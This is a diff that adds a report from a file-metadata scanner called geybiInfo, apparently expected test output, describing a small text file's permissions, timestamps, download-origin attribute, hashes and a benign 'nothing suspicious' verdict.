+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/23_note_with_download_origin.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/23_note_with_download_origin.txt
+  Size            : 1020 bytes (1020 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Extended attributes -------------------------------------------------
+  user.xdg.origin.url : http://files.example/download/note.txt
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 2875ae739772ad94559c6e16277431c4
+  SHA-1   : 9fefd0957891e5503de79aa88413329dbd8da7fd
+  SHA-256 : 45e6ce7d0d68ba84466161d8bacc7eaa292012b7e326834256dd66b46cf93dd7
+  Entropy : 4.005 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  [INFO]   origin: download origin recorded (user.xdg.origin.url): http://files.example/download/note.txt
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 1 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
